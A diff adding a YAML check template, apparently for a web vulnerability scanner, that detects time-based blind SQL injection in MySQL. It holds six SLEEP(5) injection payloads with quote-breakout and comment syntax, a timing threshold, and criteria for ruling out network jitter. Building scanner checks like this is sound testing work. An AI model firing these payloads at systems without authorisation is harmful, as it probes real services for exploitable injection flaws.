@@ -1,0 +1,32 @@
+vuln_class: sqli-blind-time-mysql
+title: SQL Injection — Blind Time-Based (MySQL)
+description: >
+  Time-based blind SQLi for MySQL/MariaDB: inject SLEEP(5) in several breakout
+  contexts and flag responses that take ~5s longer than normal.
+severity: high
+
+applicable_types: [query, body, json, cookie, header]
+
+payloads:
+  - { id: 1, value: "' OR SLEEP(5)-- -",      strategy: append }
+  - { id: 2, value: "' AND SLEEP(5)-- -",     strategy: append }
+  - { id: 3, value: '" OR SLEEP(5)-- -',      strategy: append }
+  - { id: 4, value: " OR SLEEP(5)-- -",       strategy: append }
+  - { id: 5, value: "') OR SLEEP(5)-- -",     strategy: append }
+  - { id: 6, value: "'; SELECT SLEEP(5)-- -", strategy: append }
+
+scan:
+  # Time-based needs no baseline body comparison — the delay itself is the signal.
+  baseline_samples: 0
+  gate:
+    time_threshold_ms: 4500
+
+verdict:
+  criteria: >
+    Conclude "vulnerable" only if the response for a SLEEP(5) payload is delayed
+    by roughly 5 seconds while normal requests are fast, AND the delay tracks the
+    payload. Consistent ~5s delays across multiple SLEEP payloads strengthen it.
+  false_positive_notes: >
+    A single slow response can be network jitter or general server load. The delay
+    must correlate specifically with the SLEEP payload, not appear on unrelated
+    requests.
